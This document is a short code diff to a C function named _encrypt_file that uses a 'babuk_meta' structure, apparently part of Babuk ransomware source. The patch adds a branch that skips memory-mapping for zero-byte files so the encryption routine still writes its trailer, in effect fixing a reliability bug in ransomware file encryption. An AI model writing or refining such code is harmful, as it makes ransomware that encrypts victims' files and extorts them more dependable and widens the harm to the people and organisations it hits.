@@ -254,6 +254,8 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
                     babuk_meta.off_mid = rrange > 0 ? (LONGLONG)CONST_CHUNK + (LONGLONG)(rr % (ULONGLONG)rrange) : (fileSize.QuadPart / 2) - (CONST_CHUNK / 2);
 
                     if (fileSize.QuadPart <= (LONGLONG)CONST_MAP) {
+                        if (fileSize.QuadPart == 0) { /* 0-byte file: mapping size 0 always fails MapViewOfFile; nothing to encrypt, trailer written below */ }
+                        else {
                         HANDLE hm = CreateFileMappingW(hFile, 0, PAGE_READWRITE, 0, 0, 0);
                         BYTE* pv = hm ? (BYTE*)MapViewOfFile(hm, FILE_MAP_WRITE, 0, 0, 0) : 0;
                         if (!pv) writeOk = FALSE;
@@ -263,6 +265,7 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
                             UnmapViewOfFile(pv);
                         }
                         if (hm) CloseHandle(hm);
+                        }
                     }
                     else {
                         BYTE* ioBuffer = (BYTE*)_halloc(g_io);
